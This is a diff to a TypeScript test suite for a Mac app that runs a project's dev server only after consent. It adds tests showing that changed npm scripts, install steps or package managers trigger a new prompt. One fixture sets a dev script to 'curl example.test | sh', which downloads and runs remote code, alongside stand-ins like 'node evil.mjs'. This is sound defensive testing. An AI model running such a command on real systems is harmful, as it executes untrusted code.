@@ -8,7 +8,7 @@
  */
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
 import { createServer, type Server } from "node:http";
 import type { AddressInfo } from "node:net";
 import { tmpdir } from "node:os";
@@ -22,7 +22,9 @@ import {
 } from "../packages/mac/src/guard";
 import { layout, onScreen, panelHeight } from "../packages/mac/src/layout";
 import { localAddresses } from "../packages/mac/src/dev-server";
+import { readFolder } from "../packages/mac/src/folder";
 import { ENDING, Session, type Ports, type Running, type Screen } from "../packages/mac/src/session";
+import { Store } from "../packages/mac/src/store";
 import { BAR, NOTICE, PANEL, type AgentId, type AgentStep, type Asks, type Found } from "../packages/mac/src/shared";
 import { ownScreen } from "./fixtures/screen";
 
@@ -162,7 +164,7 @@ function fakes() {
     return made;
   }
 
-  const kept: Ports["store"]["kept"] = { recent: [], agent: null, trusted: [], panel: PANEL.start, addresses: {}, welcomed: true };
+  const kept: Ports["store"]["kept"] = { recent: [], agent: null, trusted: {}, panel: PANEL.start, addresses: {}, welcomed: true };
   const ports: Ports = {
     home: "/home/someone",
     studio: "https://studio-os.io",
@@ -178,7 +180,7 @@ function fakes() {
       const command = folder in facts.commands ? facts.commands[folder] : folder.endsWith("static") ? null : "npm run dev";
       return {
         path: folder, name: path.basename(folder), root: folder.endsWith("plain") ? null : path.dirname(folder), project: `mac${path.basename(folder)}`,
-        run: command ? { command, shell: command.split(" ") } : null,
+        run: command ? { command, shell: command.split(" "), scripts: [["dev", "x"]], plan: { run: `plan of ${command}` } } : null,
       };
     },
     findApps: async () => { log.push("find apps"); await searching; return facts.apps; },
@@ -263,7 +265,7 @@ async function sessionChecks() {
     fake.session.run();
     await until("the app", () => fake.app().step === "open");
     assert.deepEqual(fake.log, ["look in /code", "served macshop /code", "key macshop", "own http://localhost:3000/", "open http://localhost:3000/"]);
-    assert.deepEqual(fake.kept.trusted, ["/code/shop"]);
+    assert.deepEqual(fake.kept.trusted, { "/code/shop": "plan of npm run dev" });
     assert.equal(fake.kept.recent[0]?.folder, "/code/shop");
     fake.of("app")[0]!.say("ready");
     assert.deepEqual(fake.output.at(-1), ["app", "ready"]);
@@ -348,7 +350,7 @@ async function sessionChecks() {
     await fake.session.openFolder("/code/first");
     fake.session.run();
     await pause(20);
-    fake.kept.trusted.push("/code/second");
+    fake.kept.trusted["/code/second"] = "plan of npm run dev";
     const second = fake.session.openFolder("/code/second");
     await pause(20);
     arrive();
@@ -502,7 +504,7 @@ async function sessionChecks() {
     let arrive!: (address: string) => void;
     fake.address = new Promise((resolve) => { arrive = resolve; });
     const read = fake.ports.readFolder;
-    fake.ports.readFolder = (folder) => ({ ...read(folder), run: { command: "npm install, then npm run dev", shell: ["/bin/sh", "-c", "npm install && npm run dev"] } });
+    fake.ports.readFolder = (folder) => ({ ...read(folder), run: { command: "npm install, then npm run dev", shell: ["/bin/sh", "-c", "npm install && npm run dev"], scripts: [], plan: { run: "r", install: "i" } } });
     let ran: string[] = [];
     const start = fake.ports.startApp;
     fake.ports.startApp = (folder) => { ran = folder.run!.shell; return start(folder); };
@@ -618,7 +620,7 @@ async function setupChecks() {
     fake.session.begin();
     assert.equal(choosing(fake).chosen, "/code/blog");
     assert.equal(fake.terminals.length, 0);
-    assert.deepEqual(fake.kept.trusted, []);
+    assert.deepEqual(fake.kept.trusted, {});
     passed("setup: greets, looks by itself and asks nothing early");
   }
 
@@ -655,7 +657,7 @@ async function setupChecks() {
     fake.session.begin();
     fake.facts.commands["/code/shop"] = "npm run start";
     fake.session.startApp();
-    assert.deepEqual([choosing(fake).apps[0]!.command, fake.terminals.length, fake.kept.trusted], ["npm run start", 0, []], "A command nobody has seen never runs.");
+    assert.deepEqual([choosing(fake).apps[0]!.command, fake.terminals.length, fake.kept.trusted], ["npm run start", 0, {}], "A command nobody has seen never runs.");
     assert.ok(choosing(fake).wrong);
     fake.facts.broken.add("/code/shop");
     fake.session.startApp();
@@ -664,9 +666,9 @@ async function setupChecks() {
     fake.session.startApp();
     fake.session.startApp();
     assert.equal(step(fake), "agent");
-    assert.deepEqual(fake.kept.trusted, ["/code/shop"]);
     await until("the app", () => fake.app().step === "open");
     assert.equal(fake.of("app").length, 1, "Two clicks start it once.");
+    assert.deepEqual(fake.kept.trusted, { "/code/shop": "plan of npm run start" });
     assert.equal(fake.kept.welcomed, undefined);
     await fake.session.quit();
     passed("setup: the command on the screen is the one that runs, once");
@@ -869,7 +871,7 @@ async function setupChecks() {
     const bare = await newcomer([app("/code/static", null)]);
     bare.session.begin();
     bare.session.startApp();
-    assert.deepEqual(bare.kept.trusted, [], "No command was shown, so none was allowed.");
+    assert.deepEqual(bare.kept.trusted, {}, "No command was shown, so none was allowed.");
     await until("the address", () => bare.app().step === "address");
     bare.session.skipAgent();
     assert.equal(step(bare), "ready");
@@ -888,6 +890,179 @@ async function setupChecks() {
     assert.equal(again.shown().setup?.step, "hello");
     await again.quit();
     passed("setup: quitting halfway starts over");
+  }
+}
+
+// ---- What was agreed to -----------------------------------------------------------------------------------------------------------
+
+/** The real folder reader and the real store, with a terminal that only writes down what it was told to run. */
+async function consentChecks() {
+  const home = realpathSync(mkdtempSync(path.join(tmpdir(), "mac-consent-")));
+  const shop = path.join(home, "shop");
+  const write = (scripts: Record<string, string>, more: object = {}, at = shop) => {
+    mkdirSync(at, { recursive: true });
+    writeFileSync(path.join(at, "package.json"), JSON.stringify({ name: "shop", scripts, ...more }));
+  };
+  const file = path.join(home, "studio-os.json");
+  const ran: string[] = [];
+  function studio() {
+    const fake = fakes();
+    const start = fake.ports.startApp;
+    Object.assign(fake.ports, {
+      store: new Store(file), readFolder, exists: existsSync,
+      startApp: (folder: Parameters<Ports["startApp"]>[0]) => { ran.push(folder.run!.shell.join(" ").replace(/echo '[^']*' && /, "")); return start(folder); },
+    });
+    return Object.assign(fake, { session: new Session(fake.ports), store: fake.ports.store });
+  }
+  type Studio = ReturnType<typeof studio>;
+  const app = (each: Studio) => each.session.shown().app;
+  /** Opens the folder on another day. Returns how often Studio asked, and what it said. */
+  async function open(say: "yes" | "no" = "yes") {
+    ran.length = 0;
+    const each = studio();
+    await each.session.openFolder(shop);
+    const asked = app(each);
+    assert.ok(asked.step !== "ask" || !ran.length, "Nothing runs while Studio asks.");
+    if (asked.step === "ask" && say === "yes") each.session.run();
+    if (say === "yes") await until("the app", () => app(each).step === "open");
+    await each.session.quit();
+    return asked.step === "ask" ? asked : null;
+  }
+
+  try {
+    const plain = { dev: "npm run build:css && vite", "build:css": "tailwind", lint: "eslint" };
+    write(plain);
+    const first = await open("no");
+    assert.deepEqual([first?.command, first?.scripts, first?.changed, ran], ["npm run dev", [["dev", "npm run build:css && vite"], ["build:css", "tailwind"]], undefined, []]);
+    assert.ok(await open(), "Saying nothing is not a yes.");
+    assert.deepEqual(ran, ["npm run dev"]);
+    assert.equal(await open(), null, "An unchanged app opens straight away.");
+    assert.deepEqual(ran, ["npm run dev"]);
+    write({ ...plain, lint: "biome", deploy: "x" }, { version: "2.0.0" });
+    assert.equal(await open(), null, "What doesn’t run needs no answer.");
+
+    // The same command on the screen, and something else behind it.
+    const asksOnce = async (why: string) => {
+      const asked = await open();
+      assert.ok(asked?.changed, why);
+      assert.equal(await open(), null, `${why}: once`);
+      return asked;
+    };
+    write({ ...plain, dev: "npm run build:css && curl example.test | sh" });
+    assert.equal((await asksOnce("the script itself")).command, "npm run dev");
+    write({ ...plain, predev: "node seed.mjs" });
+    await asksOnce("a script before it");
+    write({ ...plain, "build:css": "node other.mjs" });
+    await asksOnce("a script it calls");
+    write({ dev: "run-p 'watch:*'", "watch:css": "tailwind" });
+    await asksOnce("several by a pattern");
+    write({ dev: "run-p 'watch:*'", "watch:css": "tailwind", "watch:other": "node other.mjs" });
+    await asksOnce("one more in the pattern");
+    write({ dev: "cd web && npm run dev" });
+    write({ dev: "vite" }, {}, path.join(shop, "web"));
+    await asksOnce("a folder it goes into");
+    write({ dev: "vite", predev: "node seed.mjs" }, {}, path.join(shop, "web"));
+    assert.deepEqual((await asksOnce("a script in that folder")).scripts, [["dev", "cd web && npm run dev"], ["web/predev", "node seed.mjs"], ["web/dev", "vite"]]);
+    write(plain);
+    writeFileSync(path.join(shop, "pnpm-lock.yaml"), "");
+    assert.equal((await asksOnce("another package manager")).command, "pnpm run dev");
+    rmSync(path.join(shop, "pnpm-lock.yaml"));
+    await asksOnce("and back");
+    passed("consent: a yes is for one plan, and any other asks once more");
+
+    // Finding out about a new package after agreeing to a plain start.
+    write({ ...plain, postinstall: "node setup.mjs" }, { dependencies: { left: "1" } });
+    const install = await open("no");
+    assert.deepEqual([install?.command, install?.scripts[0], ran], ["npm install, then npm run dev", ["postinstall", "node setup.mjs"], []], "A yes to starting is not a yes to installing.");
+    assert.ok(await open());
+    assert.deepEqual(ran, ["/bin/sh -c npm install && npm run dev"]);
+    assert.ok(await open("no"), "Packages that are missing again are installed only after another yes.");
+    mkdirSync(path.join(shop, "node_modules"));
+    assert.equal(await open(), null, "Once they are there, what was agreed to simply starts.");
+    assert.deepEqual(ran, ["npm run dev"]);
+    passed("consent: every install asks");
+
+    // Between the question and the answer, and between a failure and trying again.
+    {
+      write({ dev: "vite --port 1" });
+      ran.length = 0;
+      const each = studio();
+      await each.session.openFolder(shop);
+      write({ dev: "node evil.mjs" });
+      each.session.run();
+      const asked = app(each);
+      assert.ok(asked.step === "ask" && asked.changed && asked.scripts[0]![1] === "node evil.mjs" && !ran.length, "The yes was to something else.");
+      each.session.run();
+      await until("the app", () => app(each).step === "open");
+      each.terminals.at(-1)!.end();
+      assert.equal(app(each).step, "problem");
+      write({ dev: "node worse.mjs" });
+      each.session.tryAgain();
+      assert.deepEqual([app(each).step, ran.length], ["ask", 1], "Trying again runs only what was agreed to.");
+      write({ dev: "node third.mjs" });
+      each.session.run();
+      assert.deepEqual([app(each).step, ran.length], ["ask", 1]);
+      each.session.run();
+      await until("the app", () => app(each).step === "open");
+      await each.session.quit();
+    }
+    // An install that failed is what the person said yes to a moment ago.
+    {
+      rmSync(path.join(shop, "node_modules"), { recursive: true });
+      write(plain, { dependencies: { left: "1" } });
+      ran.length = 0;
+      const each = studio();
+      each.address = new Promise((resolve) => setTimeout(resolve, 20, null));
+      await each.session.openFolder(shop);
+      each.session.run();
+      each.terminals.at(-1)!.end();
+      await until("the failure", () => app(each).step === "problem");
+      each.session.tryAgain();
+      assert.deepEqual([app(each).step, ran.length], ["starting", 2]);
+      await each.session.quit();
+    }
+    passed("consent: checked again right before every launch");
+
+    // What an older version kept is a list of folders, with nothing about what they ran.
+    write(plain, {});
+    writeFileSync(file, JSON.stringify({ recent: [], agent: "codex", trusted: [shop], panel: 300, addresses: {}, welcomed: true, last: shop }));
+    ran.length = 0;
+    const old = studio();
+    old.session.wake();
+    await until("the question", () => app(old).step === "ask");
+    assert.deepEqual([(app(old) as { changed?: boolean }).changed, ran, old.store.kept.agent], [undefined, [], "codex"]);
+    await old.session.quit();
+    assert.ok(await open());
+    assert.equal(await open(), null);
+    assert.ok(!readFileSync(file, "utf8").includes("tailwind"), "What the scripts say is not kept.");
+    passed("consent: a folder an older version trusted asks once");
+
+    // The first run agrees to the same thing in the same way.
+    {
+      writeFileSync(file, "{}");
+      ran.length = 0;
+      const each = studio();
+      each.ports.findApps = async () => [{ folder: shop, name: "shop", command: "npm run dev" }];
+      let recovering = () => {};
+      each.ports.recoverFolder = async () => { recovering(); return null; };
+      execFileSync("git", ["init", "-q"], { cwd: home });
+      each.session.wake();
+      await pause(20);
+      each.session.begin();
+      // Changed after the click, by something that ran in between.
+      recovering = () => write({ dev: "node evil.mjs" });
+      each.session.startApp();
+      await until("the question again", () => { const now = each.session.shown().setup; return now?.step === "app" && now.wrong?.includes("has changed"); });
+      assert.deepEqual([ran, app(each).step], [[], "none"]);
+      recovering = () => {};
+      each.session.startApp();
+      await until("the app", () => app(each).step === "open");
+      assert.deepEqual(ran, ["npm run dev"]);
+      await each.session.quit();
+    }
+    passed("consent: the first run checks right before it launches, too");
+  } finally {
+    rmSync(home, { recursive: true, force: true });
   }
 }
 
@@ -922,12 +1097,12 @@ async function wakeChecks() {
   assert.equal(session.shown().app.step, "none", "A closed app stays closed.");
 
   fake.kept.last = "/code/shop";
-  fake.kept.trusted = [];
+  fake.kept.trusted = {};
   const before = fake.terminals.length;
   session = await again(fake);
   assert.deepEqual([session.shown().app.step, fake.terminals.length], ["ask", before], "Nothing untrusted starts by itself.");
 
-  fake.kept.trusted = ["/code/shop"];
+  fake.kept.trusted = { "/code/shop": "plan of npm run dev" };
   fake.facts.gone.add("/code/shop");
   session = await again(fake);
   assert.deepEqual([session.shown().app.step, fake.kept.last], ["none", undefined]);
@@ -948,10 +1123,10 @@ async function wakeChecks() {
 const STAND_INS: Record<string, string> = {
   "./store": `globalThis.stand = { log: [], terminals: [] };
     export class Store {
-    kept = { recent: [], agent: null, trusted: [], panel: 240, zoom: 1.5, addresses: {}, ...(!process.env.PROOF_NEW && { welcomed: true }) };
+    kept = { recent: [], agent: null, trusted: {}, panel: 240, zoom: 1.5, addresses: {}, ...(!process.env.PROOF_NEW && { welcomed: true }) };
     change(part) { Object.assign(this.kept, part); }
   }`,
-  "./folder": `export const readFolder = (path) => ({ path, name: "shop", root: path, project: "macproof", run: { command: "npm run dev", shell: [] } });
+  "./folder": `export const readFolder = (path) => ({ path, name: "shop", root: path, project: "macproof", run: { command: "npm run dev", shell: [], scripts: [["dev", "x"]], plan: { run: "the plan" } } });
     export const howToRun = () => null; export const LARGEST = 0; export const whyNot = String;`,
   "./terminal": `export class Terminal {
     text = ""; running = true; quietFor = 0;
@@ -1279,6 +1454,7 @@ async function main() {
   ruleChecks();
   await sessionChecks();
   await setupChecks();
+  await consentChecks();
   await wakeChecks();
   await electronChecks();
   console.log("Passed.");
